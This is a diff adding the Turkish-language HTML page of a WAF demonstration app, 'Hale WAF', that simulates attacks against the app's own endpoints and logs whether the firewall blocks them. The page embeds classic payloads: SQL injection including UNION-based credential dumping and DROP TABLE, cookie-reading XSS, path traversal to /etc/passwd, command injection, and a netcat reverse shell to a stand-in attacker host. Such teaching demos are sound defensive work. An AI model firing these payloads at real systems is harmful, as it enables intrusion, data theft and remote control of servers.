@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Hale WAF — Web Application Firewall Nasıl Çalışır?</title>
+  <link rel="stylesheet" href="style.css" />
+</head>
+<body>
+  <header>
+    <div class="logo">Hale WAF</div>
+    <p class="subtitle">Web Application Firewall'un gerçek zamanlı saldırı engelleme simülasyonu</p>
+    <div class="waf-toggle">
+      <span>WAF Durumu:</span>
+      <label class="switch">
+        <input type="checkbox" id="wafToggle" checked />
+        <span class="slider"></span>
+      </label>
+      <span id="wafStatus" class="status-on">AÇIK</span>
+    </div>
+  </header>
+
+  <main>
+    <!-- Sol: Saldırı Paneli -->
+    <section class="attack-panel">
+      <h2>Saldırı Simülatörü</h2>
+      <p class="panel-desc">Bir saldırı türü seçin ve WAF'ın nasıl tepki verdiğini izleyin.</p>
+
+      <div class="attack-cards">
+
+        <!-- SQL Injection -->
+        <div class="attack-card" data-type="sql">
+          <div class="card-header" style="">
+            <span>SQL Injection</span>
+          </div>
+          <div class="card-body">
+            <p>Veritabanı sorgusunu manipüle ederek yetkisiz veri okuma/silme girişimi.</p>
+            <div class="payloads">
+              <button class="payload-btn" data-endpoint="/api/search?q={payload}&waf={waf}"
+                data-payload="' OR 1=1 --">
+                Auth Bypass: <code>' OR 1=1 --</code>
+              </button>
+              <button class="payload-btn" data-endpoint="/api/search?q={payload}&waf={waf}"
+                data-payload="' UNION SELECT username,password FROM users --">
+                Data Dump: <code>UNION SELECT</code>
+              </button>
+              <button class="payload-btn" data-endpoint="/api/search?q={payload}&waf={waf}"
+                data-payload="'; DROP TABLE users; --">
+                Tablo Sil: <code>DROP TABLE</code>
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <!-- XSS -->
+        <div class="attack-card" data-type="xss">
+          <div class="card-header" style="">
+            <span>Cross-Site Scripting (XSS)</span>
+          </div>
+          <div class="card-body">
+            <p>Sayfaya zararlı JavaScript enjekte ederek kullanıcı verilerini çalma girişimi.</p>
+            <div class="payloads">
+              <button class="payload-btn" data-endpoint="/api/search?q={payload}&waf={waf}"
+                data-payload="&lt;script&gt;alert('XSS')&lt;/script&gt;">
+                Script Tag: <code>&lt;script&gt;alert()&lt;/script&gt;</code>
+              </button>
+              <button class="payload-btn" data-endpoint="/api/search?q={payload}&waf={waf}"
+                data-payload="&lt;img src=x onerror=alert(document.cookie)&gt;">
+                Cookie Çalma: <code>onerror=alert(cookie)</code>
+              </button>
+              <button class="payload-btn" data-endpoint="/api/search?q={payload}&waf={waf}"
+                data-payload="javascript:document.write('&lt;h1&gt;Hacked&lt;/h1&gt;')">
+                JS Protocol: <code>javascript:</code>
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <!-- DDoS -->
+        <div class="attack-card" data-type="ddos">
+          <div class="card-header" style="">
+            <span>DDoS / Rate Limiting</span>
+          </div>
+          <div class="card-body">
+            <p>Sunucuyu isteklere boğarak hizmet dışı bırakma girişimi. WAF rate limiting ile engeller.</p>
+            <div class="payloads">
+              <button class="payload-btn ddos-btn" id="ddosBtn">
+                Flood Başlat — 20 istek gönder
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <!-- Path Traversal -->
+        <div class="attack-card" data-type="path">
+          <div class="card-header" style="">
+            <span>Path Traversal</span>
+          </div>
+          <div class="card-body">
+            <p>Sunucu dosya sistemine yetkisiz erişerek şifre dosyalarını okuma girişimi.</p>
+            <div class="payloads">
+              <button class="payload-btn" data-endpoint="/api/file?path={payload}&waf={waf}"
+                data-payload="../../../etc/passwd">
+                Linux: <code>../../../etc/passwd</code>
+              </button>
+              <button class="payload-btn" data-endpoint="/api/file?path={payload}&waf={waf}"
+                data-payload="..\..\..\..\windows\system32\config">
+                Windows: <code>..\..\windows\system32</code>
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <!-- Command Injection -->
+        <div class="attack-card" data-type="cmd">
+          <div class="card-header" style="">
+            <span>Command Injection</span>
+          </div>
+          <div class="card-body">
+            <p>Sunucuda sistem komutu çalıştırarak tam kontrol ele geçirme girişimi.</p>
+            <div class="payloads">
+              <button class="payload-btn post-btn"
+                data-endpoint="/api/run?waf={waf}"
+                data-body='{"cmd":"ls"}'
+                data-payload="ls; cat /etc/passwd">
+                File Read: <code>ls; cat /etc/passwd</code>
+              </button>
+              <button class="payload-btn post-btn"
+                data-endpoint="/api/run?waf={waf}"
+                data-body='{"cmd":"ping"}'
+                data-payload="ping | nc -e /bin/sh attacker.com 4444">
+                Reverse Shell: <code>nc -e /bin/sh</code>
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <!-- Temiz İstek -->
+        <div class="attack-card" data-type="clean">
+          <div class="card-header" style="">
+            <span>Normal / Temiz İstek</span>
+          </div>
+          <div class="card-body">
+            <p>Zararlı payload içermeyen normal bir kullanıcı isteği. WAF geçirir.</p>
+            <div class="payloads">
+              <button class="payload-btn" data-endpoint="/api/search?q={payload}&waf={waf}"
+                data-payload="laptop bilgisayar">
+                Arama: <code>laptop bilgisayar</code>
+              </button>
+              <button class="payload-btn" data-endpoint="/api/file?path={payload}&waf={waf}"
+                data-payload="documents/report.pdf">
+                Dosya: <code>documents/report.pdf</code>
+              </button>
+            </div>
+          </div>
+        </div>
+
+      </div>
+    </section>
+
+    <!-- Sağ: Log Paneli -->
+    <section class="log-panel">
+      <div class="log-header">
+        <h2>WAF Log Akışı</h2>
+        <div class="log-stats">
+          <span class="stat blocked-stat">Engellendi: <b id="blockedCount">0</b></span>
+          <span class="stat allowed-stat">İzin: <b id="allowedCount">0</b></span>
+        </div>
+        <button id="clearBtn" class="clear-btn">Temizle</button>
+      </div>
+      <div id="logContainer" class="log-container">
+        <div class="log-empty">
+          <p>Henüz bir saldırı simüle edilmedi.</p>
+          <p>Sol panelden bir saldırı türü seçin.</p>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <!-- Hasar Modalı -->
+  <div id="damageModal" class="modal-overlay" style="display:none">
+    <div class="modal">
+      <div class="modal-header">
+        <div>
+          <div class="modal-title" id="modalTitle">Saldırı Başarılı!</div>
+          <div class="modal-sub" id="modalSub"></div>
+        </div>
+        <button class="modal-close" id="modalClose">X</button>
+      </div>
+      <div class="modal-desc" id="modalDesc"></div>
+      <div class="modal-data-wrap">
+        <div class="modal-data-label">SIZIRILAN / GERCEKLESEN HASAR:</div>
+        <pre class="modal-data" id="modalData"></pre>
+      </div>
+      <div class="modal-footer">
+        <span>WAF acik olsaydi bu saldiri engellenirdi.</span>
+        <button class="enable-waf-btn" id="enableWafBtn">WAF'i Ac</button>
+      </div>
+    </div>
+  </div>
+
+  <script src="app.js"></script>
+</body>
+</html>
